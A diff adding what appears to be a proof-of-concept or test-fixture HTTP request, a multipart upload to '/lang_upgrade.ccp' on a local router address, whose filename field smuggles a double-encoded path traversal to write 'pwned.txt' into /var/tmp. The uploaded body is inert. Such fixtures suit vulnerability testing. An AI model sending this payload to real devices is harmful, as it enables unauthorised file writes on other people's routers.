@@ -1,0 +1,10 @@
+POST /lang_upgrade.ccp HTTP/1.1
+Host: 192.168.0.1
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundary7MA4YWxkTrZu0gZ
+
+------WebKitFormBoundary7MA4YWxkTrZu0gZ
+Content-Disposition: form-data; name="upload"; filename="..%252f..%252fvar%252ftmp%252fpwned.txt"
+Content-Type: application/octet-stream
+
+[inert sample data]
+------WebKitFormBoundary7MA4YWxkTrZu0gZ--
